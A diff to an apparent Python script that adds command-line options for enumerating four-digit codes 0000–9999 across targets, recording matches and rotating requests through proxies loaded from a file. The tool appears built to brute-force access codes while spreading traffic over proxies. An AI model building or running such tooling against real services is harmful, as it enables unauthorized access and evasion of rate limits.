-    parser.add_argument("--no-proxy", action="store_true", help="use the direct connection only")
+    parser.add_argument("--fresh", action="store_true",
+                        help="ignore the checkpoint and re-check all codes")
+    parser.add_argument("--no-proxy", action="store_true",
+                        help="use the direct connection only")
+    parser.add_argument("--stop-on-match", action="store_true",
+                        help="halt the whole run after the first MATCH "
+                             "(default: scan every target, record each match)")
+    parser.add_argument("--proxy-file",
+                        help="load proxies from a file (one http://ip:port per line); "
+                             "a sibling .json with exit_ip data is used when present")
     return parser.parse_args()
 
 
@@ -471,6 +662,11 @@ if __name__ == "__main__":
     args = parse_args()
     if args.no_proxy:
         PROXY_LIST.clear()
+    elif args.proxy_file:
+        load_proxy_file(args.proxy_file)
+        if not PROXY_LIST:
+            sys.exit(f"--proxy-file {args.proxy_file} contained no proxies")
+        print(f"Loaded {len(PROXY_LIST)} proxies from {args.proxy_file}")
     if args.end < args.start:
         sys.exit("--end must be >= --start")
     codes = [f"{i:04d}" for i in range(args.start, args.end + 1)]
